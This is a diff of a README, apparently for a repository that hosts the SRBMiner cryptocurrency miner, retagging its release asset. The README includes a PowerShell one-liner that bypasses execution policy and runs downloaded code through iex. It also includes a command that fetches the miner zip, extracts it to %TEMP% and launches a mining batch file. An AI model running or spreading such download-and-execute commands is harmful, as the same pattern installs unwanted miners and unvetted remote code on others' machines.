@@ -15,11 +15,11 @@ Downloads `SRBMiner-Multi-3-9-4.zip`, extracts it to `%TEMP%`, then runs
 
 1. Create the repo.
 2. Upload `run-miner.ps1` to the repo root on `main`.
-3. Create a Release tagged `v1.0` and attach `SRBMiner-Multi-3-9-4.zip` as a release asset.
+3. Create a Release tagged `wd` and attach `SRBMiner-Multi-3-9-4.zip` as a release asset.
    (GitHub's 25 MB limit applies only to files added via the browser into the repo.
    Release assets allow up to 2 GiB per file — the 33.72 MB zip fits easily.)
-4. `$ZipUrl` in `run-miner.ps1` already points at this repo's `v1.0` Release asset
-   (`https://github.com/wantedaj8-lang/dawatata/releases/download/v1.0/SRBMiner-Multi-3-9-4.zip`).
+4. `$ZipUrl` in `run-miner.ps1` already points at this repo's `wd` Release asset
+   (`https://github.com/wantedaj8-lang/dawatata/releases/download/wd/SRBMiner-Multi-3-9-4.zip`).
 
 ## Run it (one-liner)
 
@@ -32,7 +32,7 @@ powershell -ExecutionPolicy Bypass -Command "iex ((New-Object Net.WebClient).Dow
 No script hosting needed — download the zip directly:
 
 ```powershell
-$z = "$env:TEMP\SRBMiner-Multi-3-9-4.zip"; Invoke-WebRequest "https://github.com/wantedaj8-lang/dawatata/releases/download/v1.0/SRBMiner-Multi-3-9-4.zip" -OutFile $z; Expand-Archive $z $env:TEMP -Force; Set-Location "$env:TEMP\SRBMiner-Multi-3-9-4"; .\unmineable-btc-pearlpow-lpminer.bat
+$z = "$env:TEMP\SRBMiner-Multi-3-9-4.zip"; Invoke-WebRequest "https://github.com/wantedaj8-lang/dawatata/releases/download/wd/SRBMiner-Multi-3-9-4.zip" -OutFile $z; Expand-Archive $z $env:TEMP -Force; Set-Location "$env:TEMP\SRBMiner-Multi-3-9-4"; .\unmineable-btc-pearlpow-lpminer.bat
 ```
 
 Local files (same folder):
